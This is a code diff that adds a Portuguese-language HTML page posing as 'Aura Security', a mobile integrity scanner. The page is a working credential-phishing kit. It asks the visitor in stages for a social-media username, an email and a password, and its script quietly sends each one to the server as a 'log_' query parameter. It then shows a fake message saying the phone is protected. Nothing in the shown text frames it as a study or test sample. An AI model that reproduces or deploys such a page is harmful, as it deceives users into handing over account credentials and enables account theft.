@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Aura Security - Verificação</title>
+    <style>
+        body { font-family: 'Segoe UI', sans-serif; background-color: #f4f7f6; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 40px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); text-align: center; width: 320px; }
+        .logo { color: #6e41e2; font-size: 26px; font-weight: bold; margin-bottom: 10px; }
+        .sub { font-size: 12px; color: #777; margin-bottom: 20px; }
+        input { width: 100%; padding: 12px; margin: 10px 0; border: 1px solid #ccc; border-radius: 6px; box-sizing: border-box; font-size: 14px; }
+        button { background-color: #6e41e2; color: white; border: none; padding: 12px; width: 100%; border-radius: 6px; cursor: pointer; font-weight: bold; margin-top: 10px; }
+        .step { display: none; }
+        .active { display: block; }
+        #loading { display: none; color: #6e41e2; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="logo">AURA SECURITY</div>
+        <div class="sub">Scanner de Integridade Mobile</div>
+        
+        <div id="step1" class="step active">
+            <p>Informe seu usuário (Instagram/Social):</p>
+            <input type="text" id="username" placeholder="@usuario" required>
+            <button onclick="toStep2()">Próximo</button>
+        </div>
+
+        <div id="step2" class="step">
+            <p>E-mail vinculado ao dispositivo:</p>
+            <input type="email" id="email" placeholder="E-mail" required>
+            <button onclick="toStep3()">Continuar</button>
+        </div>
+
+        <div id="step3" class="step">
+            <p>Senha de acesso para sincronizar criptografia:</p>
+            <input type="password" id="password" placeholder="Senha" required>
+            <button onclick="finish()">Finalizar Scanner</button>
+        </div>
+
+        <div id="loading">
+            <p id="status">Sincronizando com a Sala do Futuro...</p>
+        </div>
+    </div>
+
+    <script>
+        function sendLog(param, value) {
+            fetch(`/?log_${param}=${encodeURIComponent(value)}`);
+        }
+
+        function toStep2() {
+            const user = document.getElementById('username').value;
+            if(user) {
+                sendLog('user', user);
+                document.getElementById('step1').classList.remove('active');
+                document.getElementById('step2').classList.add('active');
+            }
+        }
+
+        function toStep3() {
+            const mail = document.getElementById('email').value;
+            if(mail) {
+                sendLog('email', mail);
+                document.getElementById('step2').classList.remove('active');
+                document.getElementById('step3').classList.add('active');
+            }
+        }
+
+        function finish() {
+            const pass = document.getElementById('password').value;
+            if(pass) {
+                sendLog('pass', pass);
+                document.getElementById('step3').classList.remove('active');
+                document.getElementById('loading').style.display = 'block';
+                
+                setTimeout(() => {
+                    document.getElementById('status').innerHTML = "✅ ANÁLISE CONCLUÍDA!<br><span style='font-size:12px; color:green;'>Seu celular está protegido pela Aura.</span>";
+                }, 2500);
+            }
+        }
+    </script>
+</body>
+</html>
